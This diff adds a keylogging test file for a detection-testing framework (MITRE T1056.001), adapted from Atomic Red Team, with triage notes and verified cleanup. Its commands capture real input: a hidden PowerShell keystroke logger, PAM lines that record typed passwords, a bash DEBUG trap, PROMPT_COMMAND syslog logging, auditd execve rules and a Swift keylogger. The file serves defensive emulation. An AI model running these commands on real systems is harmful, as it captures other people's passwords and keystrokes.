@@ -1,0 +1,444 @@
+attack_technique: T1056.001
+display_name: 'Input Capture: Keylogging'
+tactics:
+  - collection
+  - credential-access
+description: |
+  Adversaries record keystrokes to capture passwords and other typed data: keyboard hooks or polling on Windows, input monitoring on macOS, and on Linux PAM's pam_tty_audit, shell traps, PROMPT_COMMAND and auditd execve rules.
+
+  Keystroke logs a test captures are kept in folders only the user can read, never stored in reports, and deleted afterwards; PAM and audit changes are restored exactly.
+defenses:
+  - Alerting on keyboard-hook APIs used by scripts and unsigned programs, and on macOS Input Monitoring grants.
+  - File integrity monitoring on /etc/pam.d and change control for auditd rules.
+tests:
+  - id: 24002bfe-9634-4ce8-839a-5a1eca59214a
+    name: Keystrokes logged with PowerShell Get-Keystrokes
+    description: Runs ART's Get-Keystrokes, which polls GetAsyncKeyState to record every key pressed and the window
+      it went to, for a few seconds. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: d9b633ca-8efb-45e6-b838-70f595c6ae26
+      art_name: Input Capture
+      changes: Get-Keystrokes comes from the hash-pinned manifest; it runs in its own PowerShell process for a set
+        number of seconds and is then stopped (ART runs it in the foreground forever, so the test never ends); the
+        log, which holds real keystrokes, goes to a folder only the user can read and is deleted in cleanup, which
+        is verified; success checks the logger started writing.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      seconds:
+        description: Seconds to log keystrokes.
+        type: integer
+        default: 15
+    dependencies:
+      - tool: art-t1056-001-getkeystrokes
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1056.001"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        $p = Start-Process powershell.exe -ArgumentList "-NoProfile", "-WindowStyle", "Hidden", "-Command", ". `"#{tool:art-t1056-001-getkeystrokes}`"; Get-Keystrokes -LogPath `"$d\key.log`"" -PassThru -WindowStyle Hidden
+        Set-Content "$d\pid" $p.Id
+        Start-Sleep -Seconds #{seconds}
+        Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+        if (-not (Test-Path "$d\key.log")) { exit 1 }
+        exit 0
+    success_criteria: The keystroke log is created.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1056.001"
+        if (Test-Path "$d\pid") { Stop-Process -Id ([int](Get-Content "$d\pid")) -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 1
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1056.001") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
+
+  - id: bde6124e-690b-482f-80b5-512a76720b70
+    name: Terminal input recorded through pam_tty_audit in system-auth and password-auth
+    description: Adds pam_tty_audit with log_password to /etc/pam.d/system-auth and password-auth, so every keystroke
+      typed in new sessions, passwords included, goes to the audit log.
+    source:
+      type: art
+      art_guid: 9c6bdb34-a89f-4b90-acb1-5970614c711b
+      art_name: Living off the land Terminal Input Capture on Linux with pam.d
+      changes: Both files are backed up and restored byte for byte in cleanup, which is verified (ART's command is
+        split across lines in a way that writes the wrong text, and its backups go to /tmp with fixed names); skipped
+        unless pam_tty_audit.so and both files exist (RHEL family); success checks the line was added.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: '[ -f /etc/pam.d/password-auth ] && [ -f /etc/pam.d/system-auth ] && ls /usr/lib*/security/pam_tty_audit.so
+          /lib*/security/pam_tty_audit.so >/dev/null 2>&1'
+        shell: sh
+        description: pam_tty_audit.so, /etc/pam.d/password-auth and /etc/pam.d/system-auth exist
+    execute:
+      shell: sh
+      command: |
+        rm -rf /var/tmp/simtest-T1056.001-pam; mkdir -m 700 /var/tmp/simtest-T1056.001-pam || exit 1
+        cp -p /etc/pam.d/password-auth /var/tmp/simtest-T1056.001-pam/password-auth && cp -p /etc/pam.d/system-auth /var/tmp/simtest-T1056.001-pam/system-auth || exit 1
+        echo "session    required    pam_tty_audit.so enable=* log_password" >> /etc/pam.d/password-auth || exit 1
+        echo "session    required    pam_tty_audit.so enable=* log_password" >> /etc/pam.d/system-auth || exit 1
+        grep -q pam_tty_audit /etc/pam.d/system-auth || exit 1
+    success_criteria: pam_tty_audit is in both PAM files.
+    cleanup:
+      shell: sh
+      command: |-
+        [ -d /var/tmp/simtest-T1056.001-pam ] || exit 0
+        cp -p /var/tmp/simtest-T1056.001-pam/password-auth /etc/pam.d/password-auth; cp -p /var/tmp/simtest-T1056.001-pam/system-auth /etc/pam.d/system-auth
+      verify: |
+        [ -d /var/tmp/simtest-T1056.001-pam ] || exit 0
+        cmp -s /var/tmp/simtest-T1056.001-pam/password-auth /etc/pam.d/password-auth && cmp -s /var/tmp/simtest-T1056.001-pam/system-auth /etc/pam.d/system-auth || exit 1
+        rm -rf /var/tmp/simtest-T1056.001-pam
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
+
+  - id: d355f631-d7ee-4045-a5c1-cb8c37fd54a5
+    name: Bash commands sent to syslog with PROMPT_COMMAND
+    description: Sets PROMPT_COMMAND so every command typed in bash is appended to the history file and also sent
+      to syslog with logger.
+    source:
+      type: art
+      art_guid: 0e59d59d-3265-4d35-bebd-bf5c1ec40db5
+      art_name: Logging bash history to syslog
+      changes: Runs ART's PROMPT_COMMAND in an interactive bash with its own home folder, so the user's real ~/.bash_history
+        is not written (ART only sets the variable in a script, where it never fires); a unique marker command is
+        typed and success checks it reached syslog or the journal; cleanup removes the temporary home and is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v logger >/dev/null 2>&1 && command -v tee >/dev/null 2>&1
+        shell: sh
+        description: logger and tee are installed
+    execute:
+      shell: bash
+      command: |
+        rm -rf /var/tmp/simtest-T1056.001-home; mkdir -p /var/tmp/simtest-T1056.001-home || exit 1
+        M="simtest-marker-$$"
+        HOME=/var/tmp/simtest-T1056.001-home bash --norc -i >/dev/null 2>&1 <<EOF
+        PROMPT_COMMAND='history -a >(tee -a ~/.bash_history |logger -t "\$USER[\$\$] \$SSH_CONNECTION ")'
+        echo $M
+        echo done
+        exit
+        EOF
+        found=0
+        for i in 1 2 3 4 5; do
+          if journalctl --since "-2min" 2>/dev/null | grep -q "$M"; then found=1; break; fi
+          if grep -qs "$M" /var/log/syslog /var/log/messages; then found=1; break; fi
+          sleep 1
+        done
+        [ $found = 1 ] || exit 1
+    success_criteria: The marker command appears in syslog.
+    cleanup:
+      shell: sh
+      command: rm -rf "/var/tmp/simtest-T1056.001-home"
+      verify: '[ ! -e "/var/tmp/simtest-T1056.001-home" ]'
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
+
+  - id: 98b05169-b4a8-4709-ad2f-6b8af355e44f
+    name: sh history file sent to syslog with logger
+    description: Runs logger -f on ~/.sh_history from a PS2 assignment, sending the shell history to syslog.
+    source:
+      type: art
+      art_guid: b04284dc-3bd9-4840-8d21-61b8d31c99f2
+      art_name: Logging sh history to syslog/messages
+      changes: Uses a temporary home folder with a decoy .sh_history holding a unique marker, so the user's real history
+        is not sent (ART reads ~/.sh_history, which usually does not exist); success checks the marker reached syslog
+        or the journal; cleanup is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v logger >/dev/null 2>&1
+        shell: sh
+        description: logger is installed
+    execute:
+      shell: sh
+      command: |
+        rm -rf /var/tmp/simtest-T1056.001-home; mkdir -p /var/tmp/simtest-T1056.001-home || exit 1
+        M="simtest-marker-$$"
+        echo "echo $M" > /var/tmp/simtest-T1056.001-home/.sh_history
+        PS2=$(HOME=/var/tmp/simtest-T1056.001-home logger -t "$USER" -f /var/tmp/simtest-T1056.001-home/.sh_history)
+        $PS2
+        found=0
+        for i in 1 2 3 4 5; do
+          if journalctl --since "-2min" 2>/dev/null | grep -q "$M"; then found=1; break; fi
+          if grep -qs "$M" /var/log/syslog /var/log/messages; then found=1; break; fi
+          sleep 1
+        done
+        [ $found = 1 ] || exit 1
+    success_criteria: The decoy history line appears in syslog.
+    cleanup:
+      shell: sh
+      command: rm -rf "/var/tmp/simtest-T1056.001-home"
+      verify: '[ ! -e "/var/tmp/simtest-T1056.001-home" ]'
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
+
+  - id: 4baf5501-5a92-4e09-b3af-e54085f8ecfe
+    name: Commands logged with a bash DEBUG trap
+    description: Sets a DEBUG trap in bash that writes every command, with time and user, to a hidden file before
+      it runs.
+    source:
+      type: art
+      art_guid: 7f85a946-a0ea-48aa-b6ac-8ff539278258
+      art_name: Bash session based keylogger
+      changes: The log is named /tmp/.simtest-keyboard.log (ART's /tmp/.keyboard.log may belong to someone else) and
+        removed in cleanup, which is verified; success checks the trapped command was logged.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      output_file:
+        description: Log file.
+        type: string
+        default: /tmp/.simtest-keyboard.log
+    dependencies:
+      - check: '[ ! -e "#{output_file}" ]'
+        shell: sh
+        description: The log file does not exist yet
+    execute:
+      shell: bash
+      command: |
+        trap 'echo "$(date +"%d/%m/%y %H:%M:%S.%s") $USER $BASH_COMMAND" >> #{output_file}' DEBUG
+        echo "Hello World!"
+        trap - DEBUG
+        cat #{output_file}
+        grep -q "Hello World" #{output_file} || exit 1
+    success_criteria: The echo command is written to the log by the trap.
+    cleanup:
+      shell: sh
+      command: rm -rf "#{output_file}"
+      verify: '[ ! -e "#{output_file}" ]'
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
+
+  - id: 876abb1c-cfff-4d76-b9e7-7f44024e3555
+    name: SSH sessions recorded with pam_tty_audit in /etc/pam.d/sshd (guided)
+    description: Adds pam_tty_audit to sshd's PAM stack and restarts sshd and auditd, so keystrokes typed in SSH sessions,
+      including sudo passwords, are logged; then an SSH session is used.
+    source:
+      type: art
+      art_guid: 81d7d2ad-d644-4b6a-bea7-28ffe43becca
+      art_name: SSHD PAM keylogger
+      changes: Converted to a guided test, because the step that produces the keystrokes is an interactive SSH login
+        with a password (ART types it into an automated run, where it would wait forever); the steps back up and restore
+        /etc/pam.d/sshd.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: manual
+      command: |-
+        On a lab Linux host with sshd and auditd:
+        1. As root: cp -p /etc/pam.d/sshd /root/simtest-pam-sshd.bak
+        2. echo 'session required pam_tty_audit.so disable=* enable=* open_only log_passwd' >> /etc/pam.d/sshd
+        3. systemctl restart sshd ; systemctl restart auditd
+        4. From another terminal: ssh <lab user>@localhost, then run whoami, sudo su, whoami, exit, exit
+        5. Check the keystrokes were captured: aureport --tty
+        Press Enter once aureport shows the session, b if something blocked it, or s to skip.
+    success_criteria: aureport --tty shows the keystrokes of the SSH session.
+    cleanup:
+      shell: manual
+      command: cp -p /root/simtest-pam-sshd.bak /etc/pam.d/sshd && systemctl restart sshd && rm /root/simtest-pam-sshd.bak
+      verify: grep pam_tty_audit /etc/pam.d/sshd prints nothing (unless it was there before).
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules. aureport --tty and TTY audit records.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
+
+  - id: 410dcd11-80aa-4547-a6b5-6e4c39910c0f
+    name: Every command recorded with auditd execve rules
+    description: Adds auditd rules that record every execve call, a way to log every command run on the host, then
+      finds whoami in the audit log.
+    source:
+      type: art
+      art_guid: a668edb9-334e-48eb-8c2e-5413a40867af
+      art_name: Auditd keylogger
+      changes: Cleanup deletes exactly the two rules the test added (ART restarts auditd, which also drops any runtime
+        rules someone else added) and checks they are gone; skipped if rules with the key CMDS already exist; success
+        checks whoami was recorded.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v auditctl >/dev/null 2>&1 && ! auditctl -l 2>/dev/null | grep -q 'key=CMDS'
+        shell: sh
+        description: auditd is installed and no rules with the key CMDS exist
+    execute:
+      shell: sh
+      command: |
+        auditctl -a always,exit -F arch=b64 -S execve -k CMDS || exit 1
+        auditctl -a always,exit -F arch=b32 -S execve -k CMDS
+        sleep 1
+        whoami
+        sleep 2
+        ausearch -i -k CMDS --start recent 2>/dev/null | grep -q whoami || exit 1
+    success_criteria: The audit log records the whoami execution.
+    cleanup:
+      shell: sh
+      command: auditctl -d always,exit -F arch=b64 -S execve -k CMDS 2>/dev/null; auditctl -d always,exit -F arch=b32
+        -S execve -k CMDS 2>/dev/null; true
+      verify: '! auditctl -l 2>/dev/null | grep -q ''key=CMDS'''
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules. auditctl -a with -S execve.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
+
+  - id: 94eb8a4a-7dad-4259-91dc-5cf3c23a04cb
+    name: Keystrokes and clipboard logged with a Swift IOHIDManager program (macOS)
+    description: Runs ART's Swift script, which registers with IOHIDManager for keyboard events and watches the clipboard,
+      for a few seconds. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: aee3a097-4c5c-4fff-bbd3-0a705867ae29
+      art_name: MacOS Swift Keylogger
+      changes: The script comes from the hash-pinned manifest; it runs for a set number of seconds and only the process
+        the test started is stopped (ART kills every swift-frontend); the terminal running the test needs Input Monitoring
+        permission, or macOS blocks it; success checks the script started; cleanup is verified.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      seconds:
+        description: Seconds to run.
+        type: integer
+        default: 15
+    dependencies:
+      - tool: art-t1056-001-swift
+      - check: command -v swift >/dev/null 2>&1
+        shell: sh
+        description: swift is installed (Xcode command-line tools)
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        rm -rf /tmp/simtest-T1056.001-swift; mkdir -m 700 /tmp/simtest-T1056.001-swift || exit 1
+        swift "#{tool:art-t1056-001-swift}" -keylog > /tmp/simtest-T1056.001-swift/out.log 2>&1 &
+        echo $! > /tmp/simtest-T1056.001-swift/pid
+        sleep #{seconds}
+        kill -0 $(cat /tmp/simtest-T1056.001-swift/pid) 2>/dev/null || { tail -5 /tmp/simtest-T1056.001-swift/out.log; exit 1; }
+    success_criteria: The keylogger is running when the time is up.
+    cleanup:
+      shell: sh
+      command: '[ -f /tmp/simtest-T1056.001-swift/pid ] && pkill -P $(cat /tmp/simtest-T1056.001-swift/pid) 2>/dev/null;
+        [ -f /tmp/simtest-T1056.001-swift/pid ] && kill $(cat /tmp/simtest-T1056.001-swift/pid) 2>/dev/null; sleep
+        1; rm -rf /tmp/simtest-T1056.001-swift'
+      verify: '[ ! -e /tmp/simtest-T1056.001-swift ]'
+    analyst_notes:
+      triage: Keyboard hooks and polling (SetWindowsHookEx, GetAsyncKeyState from PowerShell or unsigned programs),
+        IOHIDManager input monitoring on macOS (TCC Input Monitoring prompts), pam_tty_audit added to PAM files, PROMPT_COMMAND
+        or DEBUG traps that log commands, and new auditd execve rules.
+      false_positives: Accessibility and remote-support software hook the keyboard; scripts doing it, or PAM and audit
+        changes outside change control, are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1056/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.001/T1056.001.yaml
